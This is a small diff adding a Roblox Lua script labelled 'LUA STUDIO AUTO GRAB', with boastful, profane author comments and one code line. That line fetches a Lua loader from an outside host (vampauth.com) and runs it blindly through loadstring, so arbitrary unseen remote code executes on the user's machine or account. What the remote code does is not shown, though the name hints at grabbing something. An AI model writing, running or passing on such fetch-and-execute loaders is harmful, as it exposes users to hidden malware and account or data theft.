@@ -1,0 +1,6 @@
+--LUA STUDIO AUTO GRAB
+--IF IT IS RENAMED JUST KNOW ITS SKIDDED
+--MADE BY THE ONE AND ONLY CRYPTIC
+--FUCK YOU
+
+loadstring(game:HttpGet("https://vampauth.com/v1/loaders/d3cf6f97d7c61ce4a40592c7c2c0867c.lua"))()
